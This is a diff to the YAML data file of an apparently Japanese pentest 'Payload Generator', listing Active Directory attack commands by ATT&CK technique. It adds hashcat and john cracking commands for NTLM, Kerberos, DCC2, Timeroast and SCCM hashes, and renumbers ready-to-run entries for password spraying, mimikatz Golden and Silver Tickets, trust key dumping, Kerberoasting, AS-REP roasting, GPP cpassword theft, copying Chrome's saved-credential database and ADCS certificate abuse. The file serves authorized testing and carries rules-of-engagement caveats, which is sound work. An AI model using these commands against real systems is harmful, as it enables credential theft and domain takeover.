@@ -1,7 +1,7 @@
 # Payload Generator v0.4.0 — 表示payloadコマンド類（表示データ正本・実コマンド見本・Windows/AD＋プロキシチェーン経由Linux/Python）
 # 正データ: src/data/payload-commands.yaml（表示内容の編集元）
 # 参照データ: src/data/attack-catalog.json（技法ID・英語名・日本語名の照合元）
-# 収録: 18フェーズのうち見本あり15フェーズ（3〜17） / 129エントリ / 329見本
+# 収録: 18フェーズのうち見本あり15フェーズ（3〜17） / 129エントリ / 348見本
 # ビルド: python3 tools/package.py（dist/site/index.html を生成・検証）
 # 形式: YAML (PyYAML 6.0.1 の SafeLoader で参照・requirements.txt に記載)
 # 参考リンク: 各エントリに MITRE ATT&CK / Atomic Red Team / OCD AD Mindmap / 公開資料（LOLBAS・HackTricks・The Hacker Recipes 等）の URL を 1〜4 件付与
@@ -9,6 +9,7 @@
 # technique_name は attack-catalog.json の Enterprise 英語名と完全一致させる（ビルドで検証）。
 # ラベル接頭辞: 【高リスク】重大な影響・検知対象、【要管理者】管理者権限前提、【非推奨】旧式・高検知、【ROE必須】事前承認必須、
 #   【要確認】環境・バージョン・ツール依存で未確認。フェーズ17 Impactは注記のみでコマンド例を載せない。
+
 
 
 
@@ -1839,6 +1840,8 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.002/T1110.002.md
       - label: 'Orange Cyberdefense AD Mindmap: crack_hash.md'
         url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/crack_hash.md
+      - label: 'hashcat Wiki: Example hashes'
+        url: https://hashcat.net/wiki/doku.php?id=example_hashes
     samples:
       - type: cmd
         id: 13-21
@@ -1864,6 +1867,82 @@ entries:
         id: 13-26
         label: 【ROE必須】ハッシュ解析の前提と取扱い
         text: hashcat や john は取得済みハッシュをオフライン環境で解析するために使う。解析対象のハッシュ種別と件数を ROE で限定し、辞書・ルールは許可された環境で用意する。解析結果は資格情報そのものとして扱い、検証後はハッシュと結果を削除し、パスワード変更の要否を報告する。
+      - type: cmd
+        id: 13-27
+        label: hashcatでLMハッシュを解析
+        text: hashcat -m 3000 -a 0 lm.txt rockyou.txt
+      - type: cmd
+        id: 13-28
+        label: hashcatでNetNTLMv1を解析
+        text: hashcat -m 5500 -a 0 netntlmv1.txt rockyou.txt
+      - type: cmd
+        id: 13-29
+        label: hashcatでKerberos TGS AES128を解析
+        text: hashcat -m 19600 -a 0 tgs_aes128.txt rockyou.txt
+      - type: cmd
+        id: 13-30
+        label: hashcatでKerberos TGS AES256を解析
+        text: hashcat -m 19700 -a 0 tgs_aes256.txt rockyou.txt
+      - type: cmd
+        id: 13-31
+        label: hashcatでMS-Cache v2を解析
+        text: hashcat -m 2100 -a 0 dcc2.txt rockyou.txt
+      - type: cmd
+        id: 13-32
+        label: hashcatでTimeroastをマスク攻撃
+        text: hashcat -m 31300 -a 3 timeroast.txt -w 3 '?l?l?l?l?l?l?l'
+      - type: cmd
+        id: 13-33
+        label: hashcatでSCCM PXE（AES-128）を解析
+        text: hashcat -m 40177 -a 0 sccm_aes128.txt rockyou.txt
+      - type: cmd
+        id: 13-34
+        label: hashcatでSCCM PXE（AES-256）を解析
+        text: hashcat -m 40178 -a 0 sccm_aes256.txt rockyou.txt
+      - type: cmd
+        id: 13-35
+        label: ルールベースでNTLMを解析
+        text: hashcat -m 1000 -a 0 ntlm.txt rockyou.txt -r rules/best64.rule
+      - type: cmd
+        id: 13-36
+        label: マスク攻撃でNTLMを解析
+        text: hashcat -m 1000 -a 3 ntlm.txt '?u?l?l?l?l?l?d?d'
+      - type: cmd
+        id: 13-37
+        label: 解析結果を表示（NTLM）
+        text: hashcat -m 1000 ntlm.txt --show
+      - type: cmd
+        id: 13-38
+        label: johnでLMハッシュを解析
+        text: john --format=LM lm.txt --wordlist=rockyou.txt
+      - type: cmd
+        id: 13-39
+        label: johnでNetNTLMv1を解析
+        text: john --format=netntlm netntlmv1.txt --wordlist=rockyou.txt
+      - type: cmd
+        id: 13-40
+        label: johnでNetNTLMv2を解析
+        text: john --format=netntlmv2 netntlmv2.txt --wordlist=rockyou.txt
+      - type: cmd
+        id: 13-41
+        label: johnでKerberos TGSを解析
+        text: john --format=krb5tgs tgs.txt --wordlist=rockyou.txt
+      - type: cmd
+        id: 13-42
+        label: johnでAS-REPを解析
+        text: john --format=krb5asrep asrep.txt --wordlist=rockyou.txt
+      - type: cmd
+        id: 13-43
+        label: johnでMS-Cache v2を解析
+        text: john --format=mscash2 dcc2.txt --wordlist=rockyou.txt
+      - type: cmd
+        id: 13-44
+        label: johnでTimeroastを解析
+        text: john --format=timeroast timeroast.txt --wordlist=rockyou.txt
+      - type: note
+        id: 13-45
+        label: 【要確認】ハッシュ形式とモードの対応
+        text: hashcat のモード番号はハッシュ形式と一致させる。NTLM は -m 1000、NetNTLMv1/NetNTLMv2 は -m 5500/-m 5600、LM は -m 3000、MS-Cache v2（DCC2）は -m 2100、Kerberos TGS は RC4 が -m 13100、AES128 が -m 19600、AES256 が -m 19700。SCCM PXE のマスクドメディア変数は現行の公式 hashcat では -m 40177（AES-128）/ -m 40178（AES-256）で、19850 は外部カスタムモジュール用の番号。
   - phase: 13
     technique: T1110.003
     technique_name: Password Spraying
@@ -1876,15 +1955,15 @@ entries:
         url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/valid_user.md
     samples:
       - type: cmd
-        id: 13-27
+        id: 13-46
         label: 【高リスク】nxcでパスワードスプレー（置換必須）
         text: proxychains4 nxc smb {{RHOST}} -u users.txt -p '<PASSWORD>' --continue-on-success
       - type: cmd
-        id: 13-28
+        id: 13-47
         label: 【高リスク】kerbruteでパスワードスプレー（置換必須）
         text: kerbrute passwordspray -d {{DOMAIN}} users.txt '<PASSWORD>'
       - type: note
-        id: 13-29
+        id: 13-48
         label: 【ROE必須】パスワードスプレーとロックアウトの前提
         text: パスワードスプレーは少数のパスワードを多数のユーザーへ試行するため、ロックアウト閾値と観測ウィンドウ、対象ユーザー、試行回数・間隔を事前に ROE で確認する。閾値を超える試行や本番アカウントへの継続的な試行は行わず、認証ログとロックアウト発生有無を監視する。検証後は結果を記録し、取得成功したアカウントのパスワード変更を推奨する。
   - phase: 13
@@ -1897,11 +1976,11 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.md
     samples:
       - type: cmd
-        id: 13-30
+        id: 13-49
         label: 【要確認】Web設定ファイルのパスワード検索
         text: findstr /s /i /m "password" C:\inetpub\wwwroot\*.config
       - type: note
-        id: 13-31
+        id: 13-50
         label: 【高リスク】ファイル内資格情報の探索
         text: 構成ファイル・スクリプト・展開パッケージ・unattend.xml等に平文のパスワードや接続文字列が残っている場合がある。探索範囲をROEで許可されたディレクトリに限定し、見つけた資格情報はテキストへ転記せず、検証後に変更と棚卸しを推奨する。
   - phase: 13
@@ -1914,11 +1993,11 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.002/T1552.002.md
     samples:
       - type: cmd
-        id: 13-32
+        id: 13-51
         label: 【要確認】自動ログオンの平文パスワード確認
         text: reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultPassword
       - type: note
-        id: 13-33
+        id: 13-52
         label: レジストリ内資格情報の探索観点
         text: WinlogonのAutoAdminLogonとDefaultPassword、PuTTYセッション、VNC、SNMPコミュニティ名、スケジュールタスクの保存資格情報などに平文や弱い保護の資格情報が残る場合がある。レジストリ全体の一括検索は負荷と秘匿情報の取得範囲が大きくなるため、対象キーと用途をROEで限定し、見つけた値は転記しない。
   - phase: 13
@@ -1933,15 +2012,15 @@ entries:
         url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/know_vuln_auth.md
     samples:
       - type: cmd
-        id: 13-34
+        id: 13-53
         label: 【高リスク】【要確認】SYSVOLのcpassword検索
         text: findstr /s /i /m "cpassword" \\{{RHOST}}\SYSVOL\*.xml
       - type: note
-        id: 13-35
+        id: 13-54
         label: 【ROE必須】GPP cpassword探索の前提
         text: グループポリシー設定（GPP）のcpasswordはSYSVOL上のXML（Groups.xml等）に保存され、既知のAES鍵で復号可能な場合がある。読み取りは許可されたDCと共有に限定し、取得したXMLは資格情報を含むため検査後に削除する。MS14-025以降は未設定が原則だが、移行環境では残存を確認する。
       - type: cmd
-        id: 13-36
+        id: 13-55
         label: 【高リスク】Get-GPPPassword.pyでGPP資格情報を取得（置換必須）
         text: proxychains4 Get-GPPPassword.py {{DOMAIN}}/{{USER}}:'<PASSWORD>'@{{RHOST}}
   - phase: 13
@@ -1956,11 +2035,11 @@ entries:
         url: https://www.thehacker.recipes/ad/movement/credentials/dumping/web-browsers
     samples:
       - type: note
-        id: 13-37
+        id: 13-56
         label: ブラウザ資格情報の取得手順（ROE確認）
         text: ブラウザ保存資格情報は対象ブラウザ・プロファイル・OS権限の前提を確認し、ROEで許可された範囲で取得手順を定める。Chrome/EdgeのLogin DataはDPAPIやApp-Bound Encryptionで保護され、複製だけでは復号できない環境がある。取得した複製は用途を限定して管理し、作業終了後は速やかに削除する。
       - type: cmd
-        id: 13-38
+        id: 13-57
         label: 【高リスク】Chrome保存資格情報DBを複製
         text: cmd.exe /c copy /y "%LOCALAPPDATA%\Google\Chrome\User Data\Default\Login Data" C:\Temp\login.db
   - phase: 13
@@ -1975,7 +2054,7 @@ entries:
         url: https://www.thehacker.recipes/ad/movement/credentials/dumping/windows-credential-manager
     samples:
       - type: cmd
-        id: 13-39
+        id: 13-58
         label: 保存済み資格情報の一覧（cmdkey）
         text: cmdkey /list
   - phase: 13
@@ -1990,23 +2069,23 @@ entries:
         url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/trusts.md
     samples:
       - type: cmd
-        id: 13-40
+        id: 13-59
         label: 【高リスク】Golden Ticket発行（置換必須）
         text: mimikatz.exe "kerberos::golden /user:administrator /domain:{{DOMAIN}} /sid:<DOMAIN_SID> /krbtgt:<KRBTGT_NTLM> /id:500 /ptt" "exit"
       - type: cmd
-        id: 13-41
+        id: 13-60
         label: 【高リスク】ドメイントラストキーを取得
         text: mimikatz.exe "lsadump::trust /patch" "exit"
       - type: cmd
-        id: 13-42
+        id: 13-61
         label: 【高リスク】SID-History付きGolden Ticket（置換必須）
         text: mimikatz.exe "kerberos::golden /user:administrator /domain:{{DOMAIN}} /sid:<DOMAIN_SID> /sids:<TARGET_DOMAIN_SID>-519 /krbtgt:<KRBTGT_NTLM> /ptt" "exit"
       - type: note
-        id: 13-43
+        id: 13-62
         label: 【ROE必須】トラスト悪用の前提と検知
         text: lsadump::trust /patch で取得したトラストキーや SID-History 付き Golden Ticket は、親ドメイン／信頼関係のあるドメインへの権限昇格に使われる。対象ドメイン・信頼方向・SID を事前に確認し、ROE で許可された範囲に限定する。検証後はチケットを破棄し、krbtgt パスワード変更の要否とログオン／Kerberos ログを確認する。
       - type: cmd
-        id: 13-44
+        id: 13-63
         label: 【高リスク】ticketer.pyでGolden Ticketを生成（置換必須）
         text: proxychains4 ticketer.py -nthash <KRBTGT_NTLM> -domain-sid <DOMAIN_SID> -domain {{DOMAIN}} administrator
   - phase: 13
@@ -2019,7 +2098,7 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1558.002/T1558.002.md
     samples:
       - type: cmd
-        id: 13-45
+        id: 13-64
         label: 【高リスク】Silver Ticket発行（置換必須）
         text: mimikatz.exe "kerberos::golden /user:administrator /domain:{{DOMAIN}} /sid:<DOMAIN_SID> /rc4:<SERVICE_NTLM> /target:{{RHOST}} /service:cifs /ptt" "exit"
   - phase: 13
@@ -2036,23 +2115,23 @@ entries:
         url: https://www.thehacker.recipes/ad/movement/kerberos/kerberoast
     samples:
       - type: cmd
-        id: 13-46
+        id: 13-65
         label: 【高リスク】SPN設定アカウントの列挙
         text: powershell.exe -nop -c "Get-ADUser -LDAPFilter '(servicePrincipalName=*)' -Properties ServicePrincipalName | Select-Object Name,ServicePrincipalName"
       - type: note
-        id: 13-47
+        id: 13-66
         label: 【ROE必須】Kerberoastingの前提と検知
         text: KerberoastingはSPNを持つサービスアカウントのTGS-REPを取得し、オフラインでパスワード解析を試みる。対象DC・アカウント・解析範囲をROEで限定し、TGS要求（4769等）の急増とRC4利用が検知されることを確認する。解析結果の資格情報は保存せず、検証後はパスワード変更を推奨する。
       - type: cmd
-        id: 13-48
+        id: 13-67
         label: 【高リスク】RubeusでKerberoast
         text: Rubeus.exe kerberoast /outfile:C:\Temp\kerberoast.txt
       - type: cmd
-        id: 13-49
+        id: 13-68
         label: 【高リスク】GetUserSPNs.pyでKerberoast（置換必須）
         text: proxychains4 GetUserSPNs.py -request -dc-ip {{RHOST}} {{DOMAIN}}/{{USER}}:'<PASSWORD>'
       - type: cmd
-        id: 13-50
+        id: 13-69
         label: 【高リスク】targetedKerberoast.pyでACL経由のKerberoast（置換必須）
         text: proxychains4 targetedKerberoast.py -d {{DOMAIN}} -u {{USER}} -p '<PASSWORD>'
   - phase: 13
@@ -2069,19 +2148,19 @@ entries:
         url: https://www.thehacker.recipes/ad/movement/kerberos/asreproast
     samples:
       - type: cmd
-        id: 13-51
+        id: 13-70
         label: 【高リスク】事前認証無効アカウントの列挙
         text: powershell.exe -nop -c "Get-ADUser -LDAPFilter '(&(objectCategory=person)(objectClass=user)(userAccountControl:1.2.840.113556.1.4.803:=4194304))' -Properties SamAccountName | Select-Object SamAccountName"
       - type: note
-        id: 13-52
+        id: 13-71
         label: 【ROE必須】AS-REP Roastingの前提と検知
         text: AS-REP Roastingは事前認証（Kerberos pre-auth）を無効にしたアカウントへAS-REQを送り、暗号化されたAS-REPをオフライン解析する。対象アカウントとDCをROEで限定し、事前認証無効の設定と4768のログを確認する。取得したハッシュは暗号化保管し、検証後は速やかに削除する。
       - type: cmd
-        id: 13-53
+        id: 13-72
         label: 【高リスク】RubeusでAS-REP Roast
         text: Rubeus.exe asreproast /format:hashcat /outfile:C:\Temp\asrep.txt
       - type: cmd
-        id: 13-54
+        id: 13-73
         label: 【高リスク】GetNPUsers.pyでAS-REP Roast
         text: proxychains4 GetNPUsers.py {{DOMAIN}}/ -usersfile users.txt -format hashcat -outputfile asrep.txt -dc-ip {{RHOST}}
   - phase: 13
@@ -2096,27 +2175,27 @@ entries:
         url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/adcs.md
     samples:
       - type: cmd
-        id: 13-55
+        id: 13-74
         label: CA情報の確認
         text: certutil.exe -TCAInfo
       - type: cmd
-        id: 13-56
+        id: 13-75
         label: 【要確認】脆弱な証明書テンプレートを列挙
         text: certify.exe find /vulnerable
       - type: cmd
-        id: 13-57
+        id: 13-76
         label: 【高リスク】証明書を要求（置換必須）
         text: certify.exe request /ca:<CA_SERVER>\<CA_NAME> /template:<TEMPLATE_NAME>
       - type: note
-        id: 13-58
+        id: 13-77
         label: 【ROE必須】ADCS悪用の前提と検知
         text: ADCS の ESC1 等は証明書テンプレートの誤設定を利用し、対象ユーザーになりすませる証明書を取得する。検証では対象 CA・テンプレート・要求ユーザーを ROE で限定し、取得した証明書と秘密鍵は用途を限定して管理する。検証後は不要な証明書を失効・削除し、CA とテンプレートの設定を変更しない。
       - type: cmd
-        id: 13-59
+        id: 13-78
         label: 【要確認】certipyでADCSを列挙（置換必須）
         text: proxychains4 certipy find -u {{USER}}@{{DOMAIN}} -p '<PASSWORD>' -dc-ip {{RHOST}}
       - type: cmd
-        id: 13-60
+        id: 13-79
         label: 【高リスク】certipyで証明書を要求（置換必須）
         text: proxychains4 certipy req -u {{USER}}@{{DOMAIN}} -p '<PASSWORD>' -target <CA_SERVER> -template <TEMPLATE_NAME> -ca <CA_NAME>
   - phase: 14
